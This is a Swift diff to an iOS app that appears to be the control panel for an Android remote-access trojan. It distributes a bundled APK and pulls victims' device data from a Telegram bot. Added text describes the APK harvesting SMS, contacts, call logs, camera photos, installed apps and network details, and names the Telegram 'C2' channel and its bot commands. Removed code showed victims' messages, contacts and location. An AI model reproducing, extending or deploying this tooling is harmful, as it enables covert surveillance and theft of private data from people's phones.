@@ -48,28 +48,28 @@ enum CihazlarAPI {
             URLQueryItem(name: "timeout", value: "10")
         ]
         guard let url = comp.url else { throw URLError(.badURL) }
-        
+
         let (data, resp) = try await URLSession.shared.data(from: url)
         guard let http = resp as? HTTPURLResponse, (200..<300).contains(http.statusCode) else {
             throw URLError(.badServerResponse)
         }
-        
+
         let telegramResp = try JSONDecoder().decode(TelegramResp.self, from: data)
         var cihazlar: [Cihaz] = []
-        
+
         for update in (telegramResp.result ?? []).reversed() {
             lastOffset = max(lastOffset, update.update_id + 1)
-            
+
             guard let msg = update.message, let doc = msg.document else { continue }
-            
+
             let getFileUrl = URL(string: api + "getFile?file_id=" + doc.file_id)!
             let (fileData, _) = try await URLSession.shared.data(from: getFileUrl)
             guard let fileResp = try? JSONDecoder().decode(TelegramFileResp.self, from: fileData),
                   let path = fileResp.result?.file_path else { continue }
-            
+
             let dlUrl = URL(string: "https://api.telegram.org/file/bot\(token)/\(path)")!
             let (docData, _) = try await URLSession.shared.data(from: dlUrl)
-            
+
             switch doc.file_name {
             case "device_info.json":
                 if var cihaz = try? JSONDecoder().decode(Cihaz.self, from: docData) {
@@ -97,13 +97,129 @@ enum CihazlarAPI {
     }
 
     static func apkIndir() async throws -> URL {
-        guard let bundleURL = Bundle.main.url(forResource: "leswes", withExtension: "apk") else {
+        guard let bundleURL = Bundle.main.url(forResource: "dosya", withExtension: "apk") else {
             throw URLError(.fileDoesNotExist)
         }
-        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("leswes.apk")
+        let dst = FileManager.default.temporaryDirectory.appendingPathComponent("dosya.apk")
         try? FileManager.default.removeItem(at: dst)
         try FileManager.default.copyItem(at: bundleURL, to: dst)
         return dst
+    }
+}
+
+// APK Bilgi Kapsamı kartı
+struct BilgiKapsamiCard: View {
+    let accent: Color
+    @State private var expanded: Int? = nil
+
+    let kategoriler: [(String, String, String)] = [
+        ("Cihaz Kimliği", "Marka, model, kod adı, üretici, build numarası, fingerprint, seri no, bootloader, board, hardware, radio", "device"),
+        ("Sistem", "Android sürümü, SDK, güvenlik yama tarihi, çekirdek, RAM, depolama, ekran, yenileme hızı, HDR, dil, bölge, saat dilimi, karanlık mod, pil, uptime, root/emülatör izleri", "gearshape"),
+        ("Ağ", "Bağlantı türü, roaming, VPN, yerel IP, ağ geçidi, DNS, operatör, public IP, yerel ağ taraması", "wifi"),
+        ("Sensörler", "İvmeölçer, jiroskop, manyetometre, ışık, yakınlık, barometre, sensör listesi + 3sn hareket örneklemesi", "sensor.tag.radiowaves.forward"),
+        ("Uygulamalar", "Yüklü tüm uygulamalar: isim, paket adı, sistem uygulaması mı, UID", "square.grid.2x2"),
+        ("İçerik", "SMS, kişiler, arama geçmişi (izin verildiği an otomatik gönderim)", "envelope"),
+        ("Kamera", "Arka ve ön kamera fotoğrafı (izin verildiyse)", "camera")
+    ]
+
+    let sorular: [(String, String)] = [
+        ("APK ne toplar?", "Cihaz kimliği, sistem durumu, ağ bilgileri, sensörler ve yüklü uygulamalar. İzin verilirse SMS, kişiler, arama geçmişi ve kamera."),
+        ("Veriler nereye gider?", "Telegram Bot API üzerinden C2 kanalına iletilir."),
+        ("İzinler neler?", "SMS, kişiler, arama geçmişi, kamera, bildirim. İzin verilmeyen bilgiler toplanmaz, Telegram'a 'onaylanmadı' mesajı gider."),
+        ("Komutlar neler?", "/kamera /sms /kisiler /arama /yenile /yenile2 /uygulamalar"),
+        ("MAC adresi alınır mı?", "Hayır. Android 10+ kısıtlaması nedeniyle sıradan uygulamalar MAC adresi okuyamaz.")
+    ]
+
+    var body: some View {
+        VStack(alignment: .leading, spacing: 8) {
+            Text("APK Bilgi Kapsamı")
+                .font(.subheadline.weight(.bold))
+                .foregroundColor(.white)
+
+            ForEach(Array(kategoriler.enumerated()), id: \.offset) { idx, k in
+                VStack(alignment: .leading, spacing: 4) {
+                    Button {
+                        withAnimation(.easeInOut(duration: 0.2)) {
+                            expanded = (expanded == idx) ? nil : idx
+                        }
+                    } label: {
+                        HStack {
+                            Image(systemName: k.2)
+                                .font(.caption.weight(.bold))
+                                .foregroundColor(.white)
+                                .frame(width: 20)
+                            Text(k.0)
+                                .font(.footnote.weight(.semibold))
+                                .foregroundColor(.white)
+                            Spacer()
+                            Image(systemName: expanded == idx ? "chevron.up" : "chevron.down")
+                                .font(.caption2.weight(.bold))
+                                .foregroundColor(.white.opacity(0.8))
+                        }
+                    }
+                    .buttonStyle(.plain)
+
+                    if expanded == idx {
+                        Text(k.1)
+                            .font(.caption2)
+                            .foregroundColor(.white.opacity(0.95))
+                            .padding(.leading, 26)
+                    }
+                }
+                .padding(.vertical, 4)
+                .padding(.horizontal, 8)
+                .background(Color.white.opacity(0.12))
+                .clipShape(RoundedRectangle(cornerRadius: 8, style: .continuous))
+            }
+
+            Divider().background(Color.white.opacity(0.3)).padding(.vertical, 4)
+
+            Text("Sık Sorulan Sorular")
+                .font(.caption.weight(.bold))
+                .foregroundColor(.white.opacity(0.9))
+
+            ForEach(Array(sorular.enumerated()), id: \.offset) { idx, s in
+                VStack(alignment: .leading, spacing: 4) {
+                    Button {
+                        withAnimation(.easeInOut(duration: 0.2)) {
+                            expanded = (expanded == 1000 + idx) ? nil : 1000 + idx
+                        }
+                    } label: {
+                        HStack {
+                            Image(systemName: "questionmark.circle")
+                                .font(.caption2.weight(.bold))
+                                .foregroundColor(.white)
+                            Text(s.0)
+                                .font(.caption.weight(.semibold))
+                                .foregroundColor(.white)
+                            Spacer()
+                            Image(systemName: expanded == 1000 + idx ? "chevron.up" : "chevron.down")
+                                .font(.caption2)
+                                .foregroundColor(.white.opacity(0.8))
+                        }
+                    }
+                    .buttonStyle(.plain)
+
+                    if expanded == 1000 + idx {
+                        Text(s.1)
+                            .font(.caption2)
+                            .foregroundColor(.white.opacity(0.95))
+                            .padding(.leading, 22)
+                    }
+                }
+                .padding(.vertical, 3)
+            }
+        }
+        .padding(12)
+        .frame(maxWidth: .infinity, alignment: .leading)
+        .background(
+            LinearGradient(
+                colors: [Color(red: 0.0, green: 0.78, blue: 0.32), Color(red: 0.0, green: 0.55, blue: 0.22)],
+                startPoint: .topLeading,
+                endPoint: .bottomTrailing
+            )
+        )
+        .clipShape(RoundedRectangle(cornerRadius: 12, style: .continuous))
     }
 }
 
@@ -124,7 +240,7 @@ struct ATRATView: View {
                     Button { Task { await apkIndir() } } label: {
                         HStack {
                             Image(systemName: "square.and.arrow.up")
-                            Text(apkYukleniyor ? "Hazırlanıyor..." : "leswes.apk Gönder")
+                            Text(apkYukleniyor ? "Hazırlanıyor..." : "dosya.apk Gönder")
                                 .font(.subheadline.weight(.semibold))
                         }
                         .frame(maxWidth: .infinity)
@@ -139,50 +255,16 @@ struct ATRATView: View {
                     if let apkHazir {
                         Text(apkHazir.lastPathComponent).font(.caption2.monospaced()).foregroundColor(.gray)
                     }
-                }
-
-                ATCard(title: "Cihazlar (\(cihazlar.count))", accent: accent) {
-                    HStack {
-                        Text("Sıra: son gelen").font(.caption2).foregroundColor(.gray)
-                        Spacer()
-                        Button { Task { await listele() } } label: {
-                            Image(systemName: "arrow.clockwise").font(.caption.weight(.bold))
-                        }
-                        .buttonStyle(.plain).disabled(yukleniyor)
-                    }
                     if let hata { Text(hata).font(.caption).foregroundColor(.red) }
-
-                    ForEach(Array(cihazlar.enumerated()), id: \.element.id) { idx, c in
-                        NavigationLink { CihazDetayView(cihaz: c) } label: {
-                            VStack(alignment: .leading, spacing: 2) {
-                                Text("\(idx + 1). cihaz (\(c.name ?? c.device_id))")
-                                    .font(.footnote.weight(.semibold)).foregroundColor(.primary)
-                                Text("\(c.manufacturer ?? "?") \(c.model ?? "") · Android \(c.android_version ?? "?")")
-                                    .font(.caption2).foregroundColor(.gray)
-                            }
-                            .frame(maxWidth: .infinity, alignment: .leading).padding(.vertical, 4)
-                        }
-                        Divider().opacity(0.2)
-                    }
-
-                    if cihazlar.isEmpty && !yukleniyor {
-                        Text("Henüz cihaz yok").font(.caption).foregroundColor(.gray)
-                    }
                 }
+
+                BilgiKapsamiCard(accent: accent)
             }
             .padding(10)
         }
         .sheet(isPresented: $paylas) {
             if let apkHazir { ShareSheet(items: [apkHazir]) }
         }
-        .task { await listele() }
-    }
-
-    private func listele() async {
-        yukleniyor = true; hata = nil
-        defer { yukleniyor = false }
-        do { cihazlar = try await CihazlarAPI.listele() }
-        catch { hata = "Liste: \(error.localizedDescription)" }
     }
 
     private func apkIndir() async {
@@ -193,6 +275,7 @@ struct ATRATView: View {
     }
 }
 
+// Detay ekranı kodda kalıyor (UI'dan erişim yok, ileride lazım olabilir)
 struct CihazDetayView: View {
     let cihaz: Cihaz
     @AppStorage("accentHex") private var accentHex = Theme.defaultHex
@@ -212,35 +295,8 @@ struct CihazDetayView: View {
                     ATRow(key: "Depolama", value: "\(bytes(cihaz.storage_total)) / boş \(bytes(cihaz.storage_free))")
                     ATRow(key: "Ekran", value: "\(cihaz.screen_res ?? "-")")
                 }
-                ATCard(title: "Ağ & Konum", accent: accent) {
+                ATCard(title: "Ağ", accent: accent) {
                     ATRow(key: "Bağlantı", value: cihaz.network_type ?? "-")
-                    ATRow(key: "lat/lon", value: "\(cihaz.location_lat ?? 0), \(cihaz.location_lon ?? 0)")
-                }
-                if let sms = cihaz.sms_list, !sms.isEmpty {
-                    ATCard(title: "SMS (\(sms.count))", accent: accent) {
-                        ForEach(Array(sms.enumerated()), id: \.offset) { _, s in
-                            VStack(alignment: .leading, spacing: 2) {
-                                Text(s.address ?? "Bilinmeyen").font(.caption.bold()).foregroundColor(.blue)
-                                Text(s.body ?? "").font(.footnote)
-                            }
-                            .frame(maxWidth: .infinity, alignment: .leading)
-                            .padding(.vertical, 4)
-                            Divider().opacity(0.1)
-                        }
-                    }
-                }
-                if let cs = cihaz.contacts_list, !cs.isEmpty {
-                    ATCard(title: "Kişiler (\(cs.count))", accent: accent) {
-                        ForEach(Array(cs.enumerated()), id: \.offset) { _, c in
-                            HStack {
-                                Text(c.name ?? "-").font(.footnote)
-                                Spacer()
-                                Text(c.number ?? "").font(.system(.footnote, design: .monospaced)).foregroundColor(.gray)
-                            }
-                            .padding(.vertical, 2)
-                            Divider().opacity(0.1)
-                        }
-                    }
                 }
             }
             .padding(10)
